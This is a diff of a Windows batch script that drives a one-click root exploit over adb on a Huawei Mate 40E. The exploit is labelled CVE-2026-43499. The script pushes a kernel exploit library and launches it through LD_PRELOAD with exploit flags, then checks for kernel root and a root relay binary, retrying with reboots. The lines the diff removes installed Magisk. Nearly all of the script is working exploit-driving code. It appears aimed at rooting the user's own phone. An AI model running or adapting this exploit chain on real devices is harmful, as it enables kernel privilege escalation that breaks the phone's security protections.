@@ -1,238 +1,162 @@
 @echo off
-chcp 65001 >nul 2>&1
 setlocal enabledelayedexpansion
-title ä¸€é”® root + Magisk - LIO-AL00
+title OCE-AN50 Ò»¼ü root - Mate 40E / CVE-2026-43499
 cd /d "%~dp0"
 
-set "ADB=C:\Users\Administrator\adb\adb.exe"
+rem ============================================================
+rem  Mate 40E (OCE-AN50 / kirin990E / HarmonyOS 4.2.0.192 / Linux 5.10.43)
+rem  ÒÆÖ²×Ô LIO-AL00 Ò»¼ü root, Æ«ÒÆ±íÒ»ÖÂ; ashmem ½Úµã°´ OCE ĞŞÕı.
+rem ============================================================
+
+set "ADB=%~dp0..\adb.exe"
 if not exist "%ADB%" set "ADB=adb"
 set "ROUNDS=3"
 if not "%~1"=="" set "ROUNDS=%~1"
-set "MODZIP="
-if not "%~2"=="" set "MODZIP=%~2"
-set "RDIR=/data/local/tmp/magisk-adb"
-set "OUTF=%TEMP%\repro_exp.txt"
-set "ENVSTR=LD_PRELOAD=/data/local/tmp/cve.so EXP_LOG=1 ROOTSVC=1 SVC_SID=73 SVC_FINAL_INIT=1 SVC_CTX_NAME=off EXPLOIT_ATTEMPTS=8 SVC_PERM=1 SKIP_CGROUP=1 SKIP_HU=1 NO_KEEPER=1 /system/bin/true"
+set "OUTF=%TEMP%\oce_exp.txt"
+set "ENVSTR=LD_PRELOAD=/data/local/tmp/cve.so EXP_LOG=1 ROOTSVC=1 SVC_PERM=1 SKIP_CGROUP=1 SKIP_HU=1 NO_KEEPER=1 EXPLOIT_ATTEMPTS=8 /system/bin/true"
 
-rem ================= æ—¥å¿— =================
 set "LOGDIR=%~dp0logs"
 if not exist "%LOGDIR%" mkdir "%LOGDIR%"
-set "LOG=%LOGDIR%\oneclick_%RANDOM%%RANDOM%.log"
-> "%LOG%" echo [oneclick] %DATE% %TIME%  ROUNDS=%ROUNDS% MOD=%MODZIP%
+set "LOG=%LOGDIR%\root_%RANDOM%%RANDOM%.log"
+> "%LOG%" echo [oce-an50] %DATE% %TIME% ROUNDS=%ROUNDS%
 
-call :say "============================================================"
-call :say "        ä¸€é”® root + Magisk   LIO-AL00 / CVE-2026-43499"
-call :say "============================================================"
-call :say "  ææƒé‡è¯•è½®æ•°: %ROUNDS%"
-call :say "  æ—¥å¿—æ–‡ä»¶: %LOG%"
-if not "%MODZIP%"=="" call :say "  é™„å¸¦æ¨¡å—: %MODZIP%"
-call :say ""
+echo ============================================================
+echo    OCE-AN50 (Mate 40E) Ò»¼ü root   CVE-2026-43499
+echo ============================================================
+echo    ÖØÊÔÂÖÊı: %ROUNDS%
+echo    ÈÕÖ¾    : %LOG%
+echo.
 
-rem ============================================================
-rem  é˜¶æ®µ 0: å·²æœ‰ root å°±è·³è¿‡ææƒ
-rem ============================================================
-%ADB% push "%~dp0bin\hu" /data/local/tmp/hu <nul >> "%LOG%" 2>&1
-%ADB% shell chmod 755 /data/local/tmp/hu <nul >> "%LOG%" 2>&1
-%ADB% shell /data/local/tmp/hu -c id <nul > "%TEMP%\r_pre.txt" 2>nul
-findstr /c:"uid=0" "%TEMP%\r_pre.txt" >nul 2>&1
-if errorlevel 1 goto PHASE1
-call :say "  [i] æ£€æµ‹åˆ°å·²æœ‰ root é€šé“ï¼ˆrelay è¿˜æ´»ç€ï¼‰ï¼Œè·³è¿‡ææƒ"
-goto PHASE2
+rem ---------- 0. Éè±¸¼ì²é ----------
+"%ADB%" get-state >nul 2>&1
+if errorlevel 1 goto :NODEV
+echo   Éè±¸ÊôĞÔ:
+"%ADB%" shell "getprop ro.product.model; getprop ro.build.display.id; cat /proc/version"
+echo.
 
-rem ============================================================
-rem  é˜¶æ®µ 1: ææƒ
-rem ============================================================
-:PHASE1
+rem ---------- 1. ÒÑÓĞ root ¾ÍÌø¹ı ----------
+echo ---------- [1] ¼ì²éÊÇ·ñÒÑÓĞ root Í¨µÀ ----------
+"%ADB%" push "%~dp0bin\hu" /data/local/tmp/hu >nul 2>&1
+"%ADB%" shell chmod 755 /data/local/tmp/hu >nul 2>&1
+"%ADB%" shell "/data/local/tmp/hu -c id" > "%TEMP%\oce_id.txt" 2>nul
+findstr /c:"uid=0" "%TEMP%\oce_id.txt" >nul 2>&1
+if not errorlevel 1 (
+  echo   [i] relay »¹»î×Å, ÒÑ¾­ÊÇ root
+  type "%TEMP%\oce_id.txt"
+  goto :OK
+)
+
+rem ---------- 2. ÌáÈ¨ ----------
 set /a ROUND=0
-
 :TRY
 set /a ROUND+=1
-if %ROUND% GTR %ROUNDS% goto FAIL
-call :say ""
-call :say "---------- [é˜¶æ®µ1] ææƒ  ç¬¬ %ROUND%/%ROUNDS% è½® ----------"
+if %ROUND% GTR %ROUNDS% goto :GIVEUP
+echo.
+echo ---------- [2] ÌáÈ¨  µÚ %ROUND%/%ROUNDS% ÂÖ ----------
 
-%ADB% shell getprop sys.boot_completed <nul > "%TEMP%\r_bc.txt" 2>nul
-set "BC="
-set /p BC=<"%TEMP%\r_bc.txt"
-if not "%BC%"=="1" goto WAITBOOT
+rem exploit ÍË³öÊ±»áÉ¾µô×Ô¼ºµÄ .so, Ã¿ÂÖ±ØĞëÖØĞÂÍÆ
+"%ADB%" push "%~dp0bin\cve-2026-43499" /data/local/tmp/cve.so >nul 2>&1
+"%ADB%" shell rm -f /data/local/tmp/exp.log /data/local/tmp/.cve_miscfops_poison >nul 2>&1
 
-%ADB% shell rm -f /data/local/tmp/.cve_miscfops_poison /data/local/tmp/exp.log <nul >> "%LOG%" 2>&1
-%ADB% push "%~dp0bin\cve-2026-43499" /data/local/tmp/cve.so <nul >> "%LOG%" 2>&1
+echo   Æô¶¯ exploit (ºóÌ¨, Ô¼ 20~60 Ãë)...
+> "%OUTF%" echo.
+"%ADB%" shell "%ENVSTR% >/dev/null 2>&1 & echo LAUNCHED" >nul 2>&1
 
-call :say "  æ‰§è¡Œ exploit..."
-%ADB% shell "%ENVSTR%" <nul > "%OUTF%" 2>&1
-type "%OUTF%" >> "%LOG%" 2>nul
-
-rem æˆåŠŸåˆ¤æ®ï¼šå¿…é¡»åŒæ—¶æœ‰ redirect live å’Œ root=1
-rem ï¼ˆåªæœ‰ redirect live ä¸å¤Ÿï¼šCFI å¤±è´¥æ—¶ä¹Ÿä¼šæ‰“ redirect liveï¼‰
-findstr /c:"redirect live" "%OUTF%" >nul 2>&1
-if errorlevel 1 goto NO_PERMISSIVE
-findstr /c:"root=1" "%OUTF%" >nul 2>&1
-if errorlevel 1 goto NO_PERMISSIVE
-findstr /c:"exploit completed" "%OUTF%" >nul 2>&1
-if errorlevel 1 goto NO_PERMISSIVE
-
-call :say "  [OK] ææƒæˆåŠŸ"
-findstr /c:"redirect live" /c:"exploit completed" "%OUTF%"
-findstr /c:"redirect live" /c:"exploit completed" "%OUTF%" >> "%LOG%"
-findstr /c:"slide=" "%OUTF%" > "%~dp0logs\last_slide_line.txt" 2>nul
-
-rem root é€šé“ï¼šåªåšæç¤ºã€‚Magisk è¿˜æ²¡è£…æ—¶ su å¿…ç„¶ä¸å¯ç”¨ï¼Œhu ä¹Ÿå¯èƒ½å› ä¸º
-rem exploit çš„ relay è·¯å¾„å·®å¼‚è€Œæš‚æ—¶ä¸å¯ç”¨ -- éƒ½ä¸ä½œä¸ºå¤±è´¥ä¾æ®ã€‚
-%ADB% push "%~dp0bin\hu" /data/local/tmp/hu <nul >> "%LOG%" 2>&1
-%ADB% shell chmod 755 /data/local/tmp/hu <nul >> "%LOG%" 2>&1
-%ADB% shell /data/local/tmp/hu -c id <nul > "%TEMP%\r_id.txt" 2>nul
-findstr /c:"uid=0" "%TEMP%\r_id.txt" >nul 2>&1
-if not errorlevel 1 (
-  call :say "  [OK] root é€šé“: hu (relay)"
-  goto PHASE2
-)
-call :say "  [!] relay(hu) ä¸å¯ç”¨ï¼Œä½† exploit å·²æŠ¥æˆåŠŸ -- ç»§ç»­å°è¯•"
-goto PHASE2
-
-:NO_PERMISSIVE
-call :say "  [x] æœ¬è½®å¤±è´¥ï¼ˆno redirect live / no root=1ï¼‰"
-findstr /c:"leak failed" /c:"cfi stage failed" "%OUTF%" 2>nul | findstr /v /c:"exploit completed"
-
-:RETRY
-if %ROUND% GEQ %ROUNDS% goto FAIL
-call :say "  é‡å¯è®¾å¤‡é‡è¯•..."
-rem exploit å¯èƒ½è®© adbd æ–­å¼€ï¼Œå…ˆé‡è¿å† reboot
-%ADB% kill-server >nul 2>&1
-ping -n 3 127.0.0.1 >nul
-%ADB% start-server >nul 2>&1
-ping -n 2 127.0.0.1 >nul
-%ADB% reboot <nul >> "%LOG%" 2>&1
-ping -n 26 127.0.0.1 >nul
-:WAITBOOT2
-%ADB% shell getprop sys.boot_completed <nul > "%TEMP%\r_bc.txt" 2>nul
-set "BC="
-set /p BC=<"%TEMP%\r_bc.txt"
-if not "%BC%"=="1" (
-  ping -n 6 127.0.0.1 >nul
-  goto WAITBOOT2
-)
-call :say "  å·²å¼€æœº"
-goto TRY
-
-:WAITBOOT
-call :say "  ç­‰å¾…è®¾å¤‡å¯åŠ¨..."
+set /a WAIT=0
+:POLL
 ping -n 6 127.0.0.1 >nul
-%ADB% shell getprop sys.boot_completed <nul > "%TEMP%\r_bc.txt" 2>nul
-set "BC="
-set /p BC=<"%TEMP%\r_bc.txt"
-if not "%BC%"=="1" goto WAITBOOT
-goto TRY
+set /a WAIT+=5
+"%ADB%" shell "cat /data/local/tmp/exp.log" > "%OUTF%" 2>nul
+findstr /c:"exploit completed" "%OUTF%" >nul 2>&1 && goto :DONE
+findstr /c:"exploit failed" "%OUTF%" >nul 2>&1 && goto :DONE
+if %WAIT% LSS 180 goto :POLL
 
-:FAIL
-call :say ""
-call :say "============================================================"
-call :say "  [FAIL] %ROUNDS% è½®ææƒéƒ½å¤±è´¥"
-call :say "  å»ºè®®: è®¾å¤‡å†·å´ 10-15 åˆ†é’Ÿåå†è¯•"
-call :say "  æ—¥å¿—: %LOG%"
-call :say "============================================================"
-echo.
-pause
-exit /b 1
+:DONE
+type "%OUTF%" >> "%LOG%"
+findstr /c:"exploit completed" "%OUTF%" >nul 2>&1
+if errorlevel 1 goto :NO_ROOT
+findstr /c:"redirect live" "%OUTF%" >nul 2>&1
+if errorlevel 1 goto :NO_ROOT
+findstr /c:"root=1" "%OUTF%" >nul 2>&1
+if errorlevel 1 goto :NO_ROOT
+echo   [OK] exploit ±¨³É¹¦ (redirect live + root=1)
 
-rem ============================================================
-rem  é˜¶æ®µ 2: è£… Magisk
-rem ============================================================
-:PHASE2
-call :say ""
-call :say "---------- [é˜¶æ®µ2] å®‰è£… Magisk ----------"
-
-if not exist "%~dp0bin\magisk-payload\arm64-v8a\magisk" goto NOPAYLOAD
-if not exist "%~dp0bin\magisk-43499-device.sh" goto NOPAYLOAD
-
-call :say "  ç¡®ä¿ relay å®¢æˆ·ç«¯ hu å°±ä½..."
-%ADB% push "%~dp0bin\hu" /data/local/tmp/hu <nul >> "%LOG%" 2>&1
-%ADB% shell chmod 755 /data/local/tmp/hu <nul >> "%LOG%" 2>&1
-
-call :say "  éƒ¨ç½² Magisk æ–‡ä»¶..."
-%ADB% shell mkdir -p %RDIR%/assets <nul >> "%LOG%" 2>&1
-for %%f in (magisk magisk32 magiskboot magiskinit magiskpolicy busybox) do (
-  %ADB% push "%~dp0bin\magisk-payload\arm64-v8a\%%f" "%RDIR%/%%f" <nul >> "%LOG%" 2>&1
-)
-for %%f in (addon.d.sh app_functions.sh boot_patch.sh module_installer.sh uninstaller.sh util_functions.sh) do (
-  %ADB% push "%~dp0bin\magisk-payload\assets\%%f" "%RDIR%/assets/%%f" <nul >> "%LOG%" 2>&1
-)
-%ADB% push "%~dp0bin\magisk-43499-device.sh" "%RDIR%/setup.sh" <nul >> "%LOG%" 2>&1
-%ADB% shell chmod -R 755 %RDIR% <nul >> "%LOG%" 2>&1
-
-set "MODARG="
-if "%MODZIP%"=="" goto DO_UP
-call :say "  æ¨é€æ¨¡å—: %MODZIP%"
-%ADB% push "%MODZIP%" /data/local/tmp/repro_module.zip <nul >> "%LOG%" 2>&1
+rem ---------- 3. ÑéÖ¤ root Í¨µÀ ----------
+"%ADB%" push "%~dp0bin\hu" /data/local/tmp/hu >nul 2>&1
+"%ADB%" shell chmod 755 /data/local/tmp/hu >nul 2>&1
+"%ADB%" shell "/data/local/tmp/hu -c id" > "%TEMP%\oce_id.txt" 2>nul
+findstr /c:"uid=0" "%TEMP%\oce_id.txt" >nul 2>&1
 if errorlevel 1 (
-  call :say "  [!] æ¨¡å—æ¨é€å¤±è´¥ï¼Œåªè£… Magisk"
-  goto DO_UP
+  echo   [!] exploit ³É¹¦µ« hu »¹Ã»Á¬ÉÏ, µÈ 10 ÃëÔÙÊÔÒ»´Î
+  ping -n 12 127.0.0.1 >nul
+  "%ADB%" push "%~dp0bin\hu" /data/local/tmp/hu >nul 2>&1
+  "%ADB%" shell chmod 755 /data/local/tmp/hu >nul 2>&1
+  "%ADB%" shell "/data/local/tmp/hu -c id" > "%TEMP%\oce_id.txt" 2>nul
+  findstr /c:"uid=0" "%TEMP%\oce_id.txt" >nul 2>&1
+  if errorlevel 1 (
+    echo   [!] hu ÈÔ²»¿ÉÓÃ, µ«ÄÚºËÀïÒÑ¾­ÊÇ root; ÖØÅÜ±¾½Å±¾¼´¿É
+    goto :NO_ROOT
+  )
 )
-set "MODARG= /data/local/tmp/repro_module.zip"
+echo   [OK] root Í¨µÀ:
+type "%TEMP%\oce_id.txt"
+goto :OK
 
-:DO_UP
-call :say "  æ‰§è¡Œ Magisk live å®‰è£…ï¼ˆåœ/èµ· zygoteï¼Œå±å¹•ä¼šé—ªï¼‰..."
-%ADB% shell /data/local/tmp/hu sh %RDIR%/setup.sh up%MODARG% <nul > "%TEMP%\r_up.txt" 2>&1
->> "%LOG%" type "%TEMP%\r_up.txt"
-findstr /c:"magiskd" "%TEMP%\r_up.txt" >nul 2>&1
-for /f "usebackq delims=" %%l in ("%TEMP%\r_up.txt") do (
-  echo %%l
-  if not "%%l"=="" echo %%l>> "%LOG%"
-)
+:NO_ROOT
+echo   [x] ±¾ÂÖÃ»ÄÃµ½ root
+if %ROUND% GEQ %ROUNDS% goto :GIVEUP
+echo   ÖØÆôÉè±¸ºóÖØÊÔ (Ê§°ÜµÄ³¢ÊÔ¿ÉÄÜÅªÔà misc_fops, ±ØĞë»» boot)
+"%ADB%" reboot >nul 2>&1
+ping -n 30 127.0.0.1 >nul
+set /a BOOTWAIT=0
+:WAITBOOT
+"%ADB%" shell getprop sys.boot_completed > "%TEMP%\oce_bc.txt" 2>nul
+findstr /r /c:"^1" "%TEMP%\oce_bc.txt" >nul 2>&1 && goto :BOOTED
+set /a BOOTWAIT+=1
+if !BOOTWAIT! GEQ 40 goto :BOOTSTUCK
+ping -n 6 127.0.0.1 >nul
+goto :WAITBOOT
+:BOOTED
+echo   ÒÑ¿ª»ú, ¼ÌĞø
+goto :TRY
 
-%ADB% shell pm list packages <nul > "%TEMP%\r_pkg.txt" 2>nul
-findstr /c:"com.topjohnwu.magisk" "%TEMP%\r_pkg.txt" >nul 2>&1
-if not errorlevel 1 goto GETUID
-call :say "  å®‰è£… Magisk ç®¡ç†å™¨..."
-%ADB% install -r -g "%~dp0bin\Magisk-31.1.apk" <nul >> "%LOG%" 2>&1
-:GETUID
-
-%ADB% shell cmd package list packages -U com.topjohnwu.magisk <nul > "%TEMP%\r_uid.txt" 2>nul
-set "MGRUID="
-for /f "tokens=2 delims=:" %%a in ('findstr /c:"uid:" "%TEMP%\r_uid.txt"') do set "MGRUID=%%a"
-if "%MGRUID%"=="" set "MGRUID=10120"
-call :say "  æˆæƒ suï¼ˆshell + ç®¡ç†å™¨ uid=%MGRUID%ï¼‰..."
-%ADB% push "%~dp0bin\grant.sh" /data/local/tmp/grant.sh <nul >> "%LOG%" 2>&1
-%ADB% shell /data/local/tmp/hu sh /data/local/tmp/grant.sh 2000 %MGRUID% <nul >> "%LOG%" 2>&1
-
-rem ============================================================
-rem  é˜¶æ®µ 3: ç»“æœ
-rem ============================================================
-call :say ""
-call :say "============================================================"
-call :say "  ç»“æœ"
-call :say "============================================================"
-%ADB% shell /data/local/tmp/hu -c id <nul 2>&1 | findstr /c:"uid=0"
-%ADB% shell /data/local/tmp/hu magisk -v <nul 2>&1
-%ADB% shell /data/local/tmp/hu ls /debug_ramdisk/.magisk/zygisk <nul > "%TEMP%\r_z.txt" 2>nul
-findstr /c:"No such" "%TEMP%\r_z.txt" >nul 2>&1
-if errorlevel 1 (echo   Zygisk: å·²å¯ç”¨) else (echo   Zygisk: æœªå¯ç”¨)
-%ADB% shell /data/local/tmp/hu ls /data/adb/modules <nul > "%TEMP%\r_m.txt" 2>nul
-set "MODS="
-set /p MODS=<"%TEMP%\r_m.txt"
-if "%MODS%"=="" (echo   æ¨¡å—  : æ— ) else (echo   æ¨¡å—  : %MODS%)
+:OK
 echo.
-if "%MODZIP%"=="" goto NEXT_HINT
-echo   æ¨¡å—å·²è£…å…¥ï¼Œéœ€è¦è½¯é‡å¯ç”Ÿæ•ˆ:  soft_reboot.bat
-goto END
-:NEXT_HINT
-echo   ä¸‹ä¸€æ­¥:
-echo     æ¨¡å—åŠ è½½å™¨.bat     è£…æ¨¡å—ï¼ˆæ‹–å…¥ zipï¼‰
-echo     soft_reboot.bat    è½¯é‡å¯
-:END
-call :say "============================================================"
-call :say "  æ—¥å¿—å·²ä¿å­˜: %LOG%"
+echo ============================================================
+echo   ÌáÈ¨Íê³É. ³£ÓÃÃüÁî:
+echo     10_root.bat id                ÒÔ root Ö´ĞĞÒ»ÌõÃüÁî
+echo     10_root.bat getenforce        ¿´ SELinux ÏÔÊ¾Öµ (»áÏÔÊ¾ Enforcing)
+echo.
+echo   ËµÃ÷: reboot ºóÊ§Ğ§, Ã¿´Î¿ª»úÖØÅÜ±¾½Å±¾.
+echo   ÈÕÖ¾: %LOG%
+echo ============================================================
 echo.
 pause
 exit /b 0
 
-:NOPAYLOAD
-call :say "  [X] ç¼ºå°‘ payload"
+:NODEV
+echo   [X] ÕÒ²»µ½Éè±¸: ÇëÈ·ÈÏ USB µ÷ÊÔÒÑ¿ª, ÇÒÒÑÊÚÈ¨±¾»ú
+echo.
 pause
 exit /b 1
 
-rem ================= åŒå†™è¾“å‡º =================
-:say
-echo %~1
-if not "%~1"=="" echo %~1>> "%LOG%"
-goto :eof
+:BOOTSTUCK
+echo.
+echo   [X] µÈÉè±¸¿ª»ú³¬Ê± (Ô¼ 4 ·ÖÖÓ)
+echo   ÇëÊÖ¶¯¿´Ò»ÑÛÊÖ»úÆÁÄ»: ¿ÉÄÜĞèÒª½âËø / µãÒ»ÏÂ "ÔÊĞíUSBµ÷ÊÔ"
+echo   È»ºóÖØÅÜ±¾½Å±¾.
+echo   ÈÕÖ¾: %LOG%
+echo.
+pause
+exit /b 1
+
+:GIVEUP
+echo.
+echo ============================================================
+echo   [FAIL] %ROUNDS% ÂÖ¶¼Ã»³É¹¦
+echo   ½¨Òé: ÀäÈ´ 10~15 ·ÖÖÓÔÙÅÜ; ÏÈÅÜ 00_check.bat ¿´×´Ì¬
+echo   ÈÕÖ¾: %LOG%
+echo ============================================================
+echo.
+pause
+exit /b 1
